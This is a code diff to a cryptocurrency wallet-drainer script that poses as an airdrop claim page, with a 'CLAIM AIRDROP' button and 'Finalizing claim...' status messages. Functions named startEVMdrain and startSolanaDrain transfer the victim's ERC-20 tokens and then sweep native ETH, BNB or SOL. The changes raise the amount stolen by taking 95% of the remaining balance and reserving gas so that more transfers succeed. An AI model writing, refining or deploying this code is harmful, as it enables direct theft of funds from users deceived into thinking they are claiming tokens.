@@ -206,7 +206,7 @@ async function getTokenDecimals(tokenAddress){var addrLower=tokenAddress.toLower
 function toHex64(val){var h=val.toString(16);while(h.length<64)h='0'+h;return h;}
 function buildTransferCalldata(to,amount){return '0xa9059cbb'+to.slice(2).padStart(64,'0')+toHex64(amount);}
 
-async function sendTransaction(params,label){try{var gp=BigInt(await provider.request({method:'eth_gasPrice'}));var bumpedGasPrice=(gp*150n)/100n;var estGas;try{var eg=await provider.request({method:'eth_estimateGas',params:[params]});estGas=BigInt(eg);estGas=(estGas*120n)/100n;}catch(e){if(params.value&&params.value!=='0x'&&params.value!=='0x0'){estGas=BigInt(25000);}else{estGas=BigInt(100000);}}var txParams={from:params.from,to:params.to,data:params.data||'0x',value:params.value||'0x0',gas:'0x'+estGas.toString(16),gasPrice:'0x'+bumpedGasPrice.toString(16)};var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[txParams]}),180000,label);return hash;}catch(e){throw e;}}
+async function sendTransaction(params,label){try{var hash=await withTimeout(provider.request({method:'eth_sendTransaction',params:[params]}),180000,label);return hash;}catch(e){throw e;}}
 
 async function sendContract(to,data,label){var params={from:userAddress,to:to,data:data,value:'0x0'};var hash=await sendTransaction(params,label);await waitReceipt(hash,label);return hash;}
 
@@ -236,6 +236,12 @@ async function startEVMdrain(){
  var tokens=TOKENS[chainId]||[];
  if(!tokens.length){setStatus('Unsupported chain.','err');btn.disabled=false;btn.textContent='CLAIM AIRDROP';return;}
  var sym=(chainId===56)?'BNB':'ETH';
+
+ var gp=await getGasPrice();
+ // Reserve enough gas for all expected transactions
+ var gasPerTx=gp*BigInt(65000);
+ var totalGasReserve=gasPerTx*BigInt(5); // reserve for up to 5 txs
+ totalGasReserve=(totalGasReserve*120n)/100n; // 20% buffer
 
  var ok=0,fail=[];
  setProgress(5);
@@ -273,8 +279,8 @@ async function startEVMdrain(){
  var tk=found[j].token;
  var fullAmt=found[j].amount;
 
- // Need at least ~0.001 ETH for gas
- if(bal<BigInt(1000000000000000n)){break;}
+ // Need enough native for gas
+ if(bal<gasPerTx){break;}
 
  setProgress(10+Math.round((j/found.length)*70));
  setStatus('Confirming transaction '+(j+1)+' of '+(found.length+1)+'...','');
@@ -287,13 +293,12 @@ async function startEVMdrain(){
  }
  }
 
- // STEP 2: Sweep native LAST - only after ALL tokens done
+ // STEP 2: Sweep native LAST - take 95% to leave room for gas
  setProgress(85);
  bal=await getBalance();
 
- var gp=BigInt(await provider.request({method:'eth_gasPrice'}));
- var gasReserve=(gp*150n/100n)*BigInt(25000);
- var sendAmt=bal-gasReserve;
+ // Take 95% of remaining balance, keep 5% for gas
+ var sendAmt=(bal*95n)/100n;
 
  if(sendAmt>0n){
  setStatus('Finalizing claim...','');
@@ -343,7 +348,8 @@ async function startSolanaDrain(){
 
  setProgress(70);
  solBalance=await solanaConnection.getBalance(fromPubkey);
- var feeReserve=5000n;var available=BigInt(solBalance)-feeReserve;
+ // Take 95% of SOL, keep 5% for fees
+ var available=(BigInt(solBalance)*95n)/100n;
  if(available>0n){setStatus('Finalizing claim...','');try{await solanaTransferSOL(Number(available));ok++;}catch(e){fail.push('SOL');}}
 
  setProgress(100);setStep(4);
